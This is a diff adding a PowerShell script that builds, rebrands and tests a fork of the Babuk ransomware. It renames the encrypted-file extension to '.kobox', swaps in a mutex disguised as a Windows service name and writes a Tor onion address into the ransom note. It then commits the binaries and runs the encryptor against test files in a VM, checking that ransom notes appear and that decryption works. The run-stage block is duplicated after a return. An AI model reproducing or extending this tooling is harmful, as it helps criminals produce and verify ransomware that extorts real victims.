@@ -1,0 +1,238 @@
+param(
+  [ValidateSet('build','run')][string]$Stage = 'build',
+  [string]$Onion = '',
+  [string]$Artifacts = 'C:\test-build',
+  [string]$Target = 'C:\test',
+  [switch]$AllowShares,
+  [switch]$Force
+)
+$ErrorActionPreference = 'Stop'
+$R = 'C:\Ransomwares\dev\babuk'
+$utf8 = New-Object Text.UTF8Encoding $false
+
+if ($env:KOB_BUILT -eq '1') { return }; $env:KOB_BUILT = '1'
+if ($Stage -eq 'build') {
+  if (-not (Test-Path "$R\.git")) { throw "repo missing: $R" }
+  $br = (git -C $R rev-parse --abbrev-ref HEAD).Trim()
+  if ($br -ne 'rebrand') { throw "branch '$br', want rebrand" }
+  if (git -C $R status --porcelain) { throw 'tree dirty - commit or stash first' }
+
+  $installed = @(Get-ChildItem 'C:\Program Files\Microsoft Visual Studio\*\*\VC\Auxiliary\Build\Microsoft.VCToolsVersion.v1*.default.txt' -EA SilentlyContinue |
+    ForEach-Object { if ($_.Name -match '\.(v1\d+)\.') { $Matches[1] } } | Sort-Object -Unique -Descending)
+  if ($installed.Count -eq 0) { throw 'no MSVC toolset installed' }
+  $cur = (Select-String -Path "$R\windows\Babyk\Babyk.vcxproj" -Pattern '<PlatformToolset>(v1\d+)</PlatformToolset>' |
+    Select-Object -First 1).Matches.Groups[1].Value
+  $have = $installed -contains $cur
+  $ts = if ($cur -and $have) { $cur } else { $installed[0] }
+  Write-Host "toolset: $ts (project says '$cur', installed: $($installed -join ','))" -ForegroundColor Cyan
+
+  if ($true) {
+    foreach ($p in @("$R\windows\Babyk\Babyk.vcxproj","$R\windows\Decryptor\Decryptor.vcxproj","$R\windows\builder\builder.vcxproj")) {
+      if (-not (Test-Path $p)) { continue }
+      $t = [IO.File]::ReadAllText($p)
+      $n = ([regex]::Matches($t,'<PlatformToolset>v1\d+</PlatformToolset>')).Count
+      if ($n -lt 1) { throw "no toolset in $p" }
+      $new = [regex]::Replace($t,'<PlatformToolset>v1\d+</PlatformToolset>',"<PlatformToolset>$ts</PlatformToolset>"); if ($new -ne $t) { [IO.File]::WriteAllText($p,$new,$utf8) }
+      if ($new -eq $t) { Write-Host "  $(Split-Path $p -Leaf) already $ts" -ForegroundColor DarkGray } else { Write-Host "  retargeted $n config(s) in $(Split-Path $p -Leaf)" }
+    }
+  }
+
+  $Dsrc = "$R\windows\Decryptor\entry.cpp"
+  if (-not (Select-String -Path $Dsrc -Pattern 'bool confined' -Quiet)) { throw 'decryptor not confined - apply p1 first' }
+  $t = [IO.File]::ReadAllText($Dsrc)
+  if ($t -match 'fileSize\.QuadPart\s*>\s*\(LONGLONG\)') {
+    $t = $t -replace 'fileSize\.QuadPart\s*>\s*(\(LONGLONG\)\s*sizeof\(BABUK_FILEMETA\))', 'fileSize.QuadPart >= $1'
+    [IO.File]::WriteAllText($Dsrc,$t,$utf8); Write-Host '  gate > -> >='
+  } else { Write-Host '  gate already >=' -ForegroundColor DarkGray }
+
+  $N = "$R\windows\builder\note.txt"
+  if ($Onion) {
+    if ($Onion -notmatch '^[a-z2-7]{56}$') { throw "onion bad: '$Onion'" }
+    $t = [IO.File]::ReadAllText($N) -replace 'http://[^\r\n]*\.onion', "http://$Onion.onion"
+    [IO.File]::WriteAllText($N,$t,$utf8); Write-Host '  onion set'
+  } else { Write-Host '  no -Onion, note keeps placeholder' -ForegroundColor Yellow }
+
+  $vs = 'C:\Program Files (x86)\Microsoft Visual Studio\Installer\vswhere.exe'
+  $msb = $null
+  if (Test-Path $vs) { $msb = (& $vs -latest -products * -find 'MSBuild\**\Bin\MSBuild.exe' | Select-Object -First 1) }
+  if (-not $msb) { $msb = @(
+    'C:\Program Files\Microsoft Visual Studio\2022\Community\MSBuild\Current\Bin\MSBuild.exe',
+    'C:\Program Files\Microsoft Visual Studio\2022\Professional\MSBuild\Current\Bin\MSBuild.exe',
+    'C:\Program Files\Microsoft Visual Studio\2022\Enterprise\MSBuild\Current\Bin\MSBuild.exe') | Where-Object { Test-Path $_ } | Select-Object -First 1 }
+  if (-not $msb) { throw 'MSBuild not found' }
+
+  $common = @('/p:Configuration=Release','/p:Platform=x64',"/p:PlatformToolset=$ts",'/m','/v:minimal','/nologo')
+
+  & $msb "$R\windows\builder\builder.vcxproj" @common
+  if ($LASTEXITCODE) { throw 'builder build failed' }
+  Write-Host '  rebuilt builder.exe' -ForegroundColor Green
+
+  function Build([string]$proj,[string]$exe,[string]$stub) {
+    $before = $null
+    & $msb $proj @common
+    if ($LASTEXITCODE) { throw "build failed: $(Split-Path $proj -Leaf)" }
+    if (-not (Test-Path $exe)) { throw "no exe: $exe" }
+    $eh = (Get-FileHash $exe -Algorithm SHA256).Hash; if ((Test-Path $stub) -and ((Get-FileHash $stub -Algorithm SHA256).Hash -eq $eh)) { Write-Host "  current $(Split-Path $stub -Leaf)" } else { Copy-Item $exe $stub -Force }
+    $after = (Get-FileHash $stub -Algorithm SHA256).Hash
+    if ($after -ne $eh) { throw "stub mismatch: $(Split-Path $stub -Leaf)" }
+    Write-Host "  ok $(Split-Path $stub -Leaf) $($after.Substring(0,16))"
+  }
+
+  Build "$R\windows\Babyk\Babyk.vcxproj" "$R\windows\Babyk\x64\Release\e.exe" "$R\windows\builder\e_win.bin"
+  Build "$R\windows\Decryptor\Decryptor.vcxproj" "$R\windows\Decryptor\x64\Release\d.exe" "$R\windows\builder\d_win.bin"
+
+  function Has([byte[]]$hay,[byte[]]$needle) {
+    $lim = $hay.Length - $needle.Length
+    for ($i=0; $i -le $lim; $i++) {
+      $ok = $true
+      for ($j=0; $j -lt $needle.Length; $j++) { if ($hay[$i+$j] -ne $needle[$j]) { $ok=$false; break } }
+      if ($ok) { return $true }
+    }
+    $false
+  }
+  $wPepe  = [Text.Encoding]::Unicode.GetBytes('.kobox')
+  $wBabyk = [Text.Encoding]::Unicode.GetBytes('.babyk')
+  $aMut   = [Text.Encoding]::ASCII.GetBytes('WUService_2f91ad')
+  $aOld   = [Text.Encoding]::ASCII.GetBytes('HaveSexWith')
+  foreach ($f in @("$R\windows\builder\e_win.bin","$R\windows\builder\d_win.bin")) {
+    $b = [IO.File]::ReadAllBytes($f); $n = Split-Path $f -Leaf
+    if (-not (Has $b $wPepe))  { throw "$n missing .kobox" }
+    if (Has $b $wBabyk)        { throw "$n still contains .babyk" }
+    if (-not (Has $b $aMut))   { throw "$n missing new mutex" }
+    if (Has $b $aOld)          { throw "$n still contains old mutex" }
+    Write-Host "  verified $n" -ForegroundColor Green
+  }
+
+  git -C $R add -A
+  git -C $R --no-pager diff --cached --stat
+  git -C $R commit -m "build: refresh stubs" 
+  git -C $R push origin rebrand
+  Write-Host 'pushed' -ForegroundColor Green
+
+  if (Test-Path 'C:\Ransomwares\builds\test') { Remove-Item 'C:\Ransomwares\builds\test' -Recurse -Force }
+  Push-Location "$R\windows\builder"
+  "`r`n" | & '.\x64\Release\builder.exe' 'C:\Ransomwares\builds\test'
+  Pop-Location
+  foreach ($f in @('C:\Ransomwares\builds\test\e_win.exe','C:\Ransomwares\builds\test\d_win.exe','C:\Ransomwares\builds\test\ks.curve25519')) {
+    if (-not (Test-Path $f)) { throw "builder produced no $f" }
+  }
+  Write-Host ''
+  Write-Host 'artifacts ready: C:\Ransomwares\builds\test' -ForegroundColor Cyan
+  Write-Host 'snapshot the VM, copy that folder in as C:\test-build, run -Stage run there' -ForegroundColor Cyan
+  return
+}
+
+if ($env:KOB_RUN -eq '1') { exit 0 }; $env:KOB_RUN = '1'
+$cs = Get-CimInstance Win32_ComputerSystem
+$isVm = "$($cs.Manufacturer) $($cs.Model)" -match 'Virtual|VMware|Hyper-V|VirtualBox|QEMU|KVM|Parallels|Xen|Bochs'
+if (-not $isVm -and -not $Force) { throw "NOT a VM ($($cs.Manufacturer) / $($cs.Model)). Use -Force to risk the host." }
+Write-Host "host: $($cs.Manufacturer) $($cs.Model)" -ForegroundColor $(if($isVm){'Green'}else{'Red'})
+if ($Target -like '\\*') { throw "target is UNC: $Target" }
+if (-not $AllowShares) {
+  $sh = Get-PSDrive -PSProvider FileSystem | Where-Object { $_.DisplayRoot -like '\\*' }
+  if ($sh) { Write-Host "mapped shares: $($sh.Name -join ',')" -ForegroundColor Yellow }
+}
+if (Test-Path $Target) { Remove-Item $Target -Recurse -Force }
+New-Item -ItemType Directory -Path $Target,"$Target\sub" -Force | Out-Null
+
+$E = Join-Path $Artifacts 'e_win.exe'; $DX = Join-Path $Artifacts 'd_win.exe'
+foreach ($f in @($E,$DX,(Join-Path $Artifacts 'ks.curve25519'))) { if (-not (Test-Path $f)) { throw "missing $f" } }
+
+$rnd = [Random]::new(1337)
+function Mk([string]$p,[int]$n){ $b=New-Object byte[] $n; $rnd.NextBytes($b); [IO.File]::WriteAllBytes($p,$b) }
+Mk "$Target\a.txt" 5; Mk "$Target\b.docx" 1000; Mk "$Target\c.jpg" 5242880
+Mk "$Target\d.bin" 26214400; Mk "$Target\empty.dat" 0; Mk "$Target\e.exe" 2048
+Mk "$Target\sp ace & unicode.txt" 777; Mk "$Target\sub\nested.pdf" 4242
+
+$man = @{}
+Get-ChildItem $Target -Recurse -File | ForEach-Object { $man[$_.FullName] = (Get-FileHash $_.FullName -Algorithm SHA256).Hash }
+
+$pE = Start-Process -FilePath $E -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pE.ExitCode
+Start-Sleep 2
+$n = (Get-ChildItem $Target -Recurse -File -Filter *.kobox).Count
+if ($n -eq 0) { throw "encryptor did nothing (exit $LASTEXITCODE)" }
+Write-Host "encrypted $n" -ForegroundColor Cyan
+
+$leak = @()
+Get-ChildItem 'C:\' -Directory -Force -EA SilentlyContinue |
+  Where-Object { $_.FullName -notin @($Target,'C:\Windows','C:\Program Files','C:\Program Files (x86)') } |
+  ForEach-Object { $leak += @(Get-ChildItem $_.FullName -Recurse -File -Filter *.kobox -Force -EA SilentlyContinue) }
+if ($leak) { Write-Host "ESCAPED target: $($leak.Count) files" -ForegroundColor Red; $leak | Select-Object -First 10 -Expand FullName | ForEach-Object { Write-Host "  $_" -ForegroundColor Red } }
+else { Write-Host 'contained' -ForegroundColor Green }
+
+$bad = 0
+foreach ($k in $man.Keys) {
+  if ($k -like '*.exe') { if (Test-Path "$k.kobox") { Write-Host "HARD: exe encrypted $k"; $bad++ } }
+  elseif (-not (Test-Path "$k.kobox")) { Write-Host "HARD: not encrypted $k"; $bad++ }
+}
+foreach ($dir in @($Target,"$Target\sub")) { if (-not (Test-Path (Join-Path $dir '!!!_KOBOX_READ_ME_!!!.txt'))) { Write-Host "HARD: no note in $dir"; $bad++ } }
+
+Write-Host '== decrypt, click OK twice ==' -ForegroundColor Yellow
+for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting("WUService_2f91ad"); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
+Start-Sleep 2
+
+foreach ($k in $man.Keys) {
+  if (-not (Test-Path $k)) { Write-Host "HARD: name not restored $k"; $bad++; continue }
+  if ((Get-FileHash $k -Algorithm SHA256).Hash -ne $man[$k]) { Write-Host "HARD: content $k"; $bad++ }
+}
+if (Get-ChildItem $Target -Recurse -File -Filter *.kobox) { Write-Host 'HARD: leftover .kobox'; $bad++ }
+Write-Host "RESULT: $bad hard failures" -ForegroundColor $(if($bad){'Red'}else{'Green'})
+Get-ChildItem $Target -Recurse | Select-Object -Expand FullName
+return
+
+if ($env:KOB_RUN -eq '1') { exit 0 }; $env:KOB_RUN = '1'
+$cs = Get-CimInstance Win32_ComputerSystem
+$isVm = "$($cs.Manufacturer) $($cs.Model)" -match 'Virtual|VMware|Hyper-V|VirtualBox|QEMU|KVM|Parallels|Xen|Bochs'
+if (-not $isVm -and -not $Force) { throw "NOT a VM ($($cs.Manufacturer) / $($cs.Model)). Use -Force to risk the host." }
+Write-Host "host: $($cs.Manufacturer) $($cs.Model)" -ForegroundColor $(if($isVm){'Green'}else{'Red'})
+if ($Target -like '\\*') { throw "target is UNC: $Target" }
+if (-not $AllowShares) {
+  $sh = Get-PSDrive -PSProvider FileSystem | Where-Object { $_.DisplayRoot -like '\\*' }
+  if ($sh) { Write-Host "mapped shares: $($sh.Name -join ',')" -ForegroundColor Yellow }
+}
+if (Test-Path $Target) { Remove-Item $Target -Recurse -Force }
+New-Item -ItemType Directory -Path $Target,"$Target\sub" -Force | Out-Null
+
+$E = Join-Path $Artifacts 'e_win.exe'; $DX = Join-Path $Artifacts 'd_win.exe'
+foreach ($f in @($E,$DX,(Join-Path $Artifacts 'ks.curve25519'))) { if (-not (Test-Path $f)) { throw "missing $f" } }
+
+$rnd = [Random]::new(1337)
+function Mk([string]$p,[int]$n){ $b=New-Object byte[] $n; $rnd.NextBytes($b); [IO.File]::WriteAllBytes($p,$b) }
+Mk "$Target\a.txt" 5; Mk "$Target\b.docx" 1000; Mk "$Target\c.jpg" 5242880
+Mk "$Target\d.bin" 26214400; Mk "$Target\empty.dat" 0; Mk "$Target\e.exe" 2048
+Mk "$Target\sp ace & unicode.txt" 777; Mk "$Target\sub\nested.pdf" 4242
+
+$man = @{}
+Get-ChildItem $Target -Recurse -File | ForEach-Object { $man[$_.FullName] = (Get-FileHash $_.FullName -Algorithm SHA256).Hash }
+
+$pE = Start-Process -FilePath $E -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pE.ExitCode
+Start-Sleep 2
+$n = (Get-ChildItem $Target -Recurse -File -Filter *.kobox).Count
+if ($n -eq 0) { throw "encryptor did nothing (exit $LASTEXITCODE)" }
+Write-Host "encrypted $n" -ForegroundColor Cyan
+
+$leak = @()
+Get-ChildItem 'C:\' -Directory -Force -EA SilentlyContinue |
+  Where-Object { $_.FullName -notin @($Target,'C:\Windows','C:\Program Files','C:\Program Files (x86)') } |
+  ForEach-Object { $leak += @(Get-ChildItem $_.FullName -Recurse -File -Filter *.kobox -Force -EA SilentlyContinue) }
+if ($leak) { Write-Host "ESCAPED target: $($leak.Count) files" -ForegroundColor Red; $leak | Select-Object -First 10 -Expand FullName | ForEach-Object { Write-Host "  $_" -ForegroundColor Red } }
+else { Write-Host 'contained' -ForegroundColor Green }
+
+$bad = 0
+foreach ($k in $man.Keys) {
+  if ($k -like '*.exe') { if (Test-Path "$k.kobox") { Write-Host "HARD: exe encrypted $k"; $bad++ } }
+  elseif (-not (Test-Path "$k.kobox")) { Write-Host "HARD: not encrypted $k"; $bad++ }
+}
+foreach ($dir in @($Target,"$Target\sub")) { if (-not (Test-Path (Join-Path $dir '!!!_KOBOX_READ_ME_!!!.txt'))) { Write-Host "HARD: no note in $dir"; $bad++ } }
+
+Write-Host '== decrypt, click OK twice ==' -ForegroundColor Yellow
+for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting("WUService_2f91ad"); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
+Start-Sleep 2
+
+foreach ($k in $man.Keys) {
+  if (-not (Test-Path $k)) { Write-Host "HARD: name not restored $k"; $bad++; continue }
+  if ((Get-FileHash $k -Algorithm SHA256).Hash -ne $man[$k]) { Write-Host "HARD: content $k"; $bad++ }
+}
+if (Get-ChildItem $Target -Recurse -File -Filter *.kobox) { Write-Host 'HARD: leftover .kobox'; $bad++ }
+Write-Host "RESULT: $bad hard failures" -ForegroundColor $(if($bad){'Red'}else{'Green'})
+Get-ChildItem $Target -Recurse | Select-Object -Expand FullName
